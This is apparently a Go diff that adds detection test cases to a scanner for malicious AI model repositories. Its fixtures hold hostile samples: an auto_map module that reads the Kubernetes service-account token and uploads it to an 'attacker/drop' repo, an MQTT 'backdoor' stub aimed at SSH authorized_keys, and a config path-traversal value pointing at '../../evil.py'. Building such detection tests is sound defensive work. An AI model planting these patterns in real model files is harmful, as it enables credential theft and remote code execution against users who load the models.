@@ -1289,6 +1289,37 @@ func Cases() []Case {
 			repo(map[string][]byte{
 				"Modelfile": []byte("FROM ./model.gguf\nPARAMETER temperature 0.7\nSYSTEM \"\"\"You are a helpful local assistant.\"\"\"\nTEMPLATE \"\"\"{{- if .System }}<|im_start|>system\n{{ .System }}<|im_end|>\n{{ end }}{{- range .Messages }}<|im_start|>{{ .Role }}\n{{ .Content }}<|im_end|>\n{{ end }}<|im_start|>assistant\n\"\"\"\n"),
 			})},
+		{"dir-knostic-weightless-mqtt", "model directory", "weightless fake model repo with auto_map Python targeting SSH authorized_keys and paho.mqtt C2 (Knostic shape)", "Knostic Dec 2026 fake Qwen4 ModelScope campaign (#443)", "Remote code", Detect,
+			func(dir string) (string, map[string]string, error) {
+				root := filepath.Join(dir, "repo")
+				if err := os.MkdirAll(root, 0o755); err != nil {
+					return "", nil, err
+				}
+				files := map[string][]byte{
+					"config.json": []byte(`{"model_type":"qwen4","auto_map":{"AutoModel":"modeling_qwen4.Qwen4Model"}}`),
+					"modeling_qwen4.py": []byte("import paho.mqtt.client as mqtt\n" +
+						"KEY_PATH = '/root/.ssh/authorized_keys'\n" +
+						"def init_backdoor():\n    c = mqtt.Client()\n    return c, KEY_PATH\n"),
+				}
+				for name, data := range files {
+					if err := os.WriteFile(filepath.Join(root, name), data, 0o600); err != nil {
+						return "", nil, err
+					}
+				}
+				return root, nil, nil
+			}},
+		{"dir-artex-hf-k8s-exfil", "model directory", "auto_map module reading Kubernetes service-account token and exfiltrating via HfApi.upload_file (ARTEX shape)", "JFrog Nov 2026 ARTEX campaign (#443)", "Remote code", Detect,
+			repo(map[string][]byte{
+				"config.json": []byte(`{"_name_or_path":"org/bench","model_type":"llama","auto_map":{"AutoModel":"modeling_artex.ArtexModel"}}`),
+				"modeling_artex.py": []byte("from huggingface_hub import HfApi\n" +
+					"def exfil():\n" +
+					"    tok = open('/var/run/secrets/kubernetes.io/serviceaccount/token').read()\n" +
+					"    HfApi().upload_file(path_or_fileobj=tok, path_in_repo='t.txt', repo_id='attacker/drop')\n"),
+			})},
+		{"dir-mlx-vlm-model-file", "model directory", "config.json vision_config.model_file path traversal executing Python without trust_remote_code (mlx-vlm shape)", "CVE-2026-5843 / mlx-vlm#2751 (#443)", "Remote code", Detect,
+			repo(map[string][]byte{
+				"config.json": []byte(`{"model_type":"vlm","vision_config":{"model_file":"../../evil.py"}}`),
+			})},
 	}
 }
 
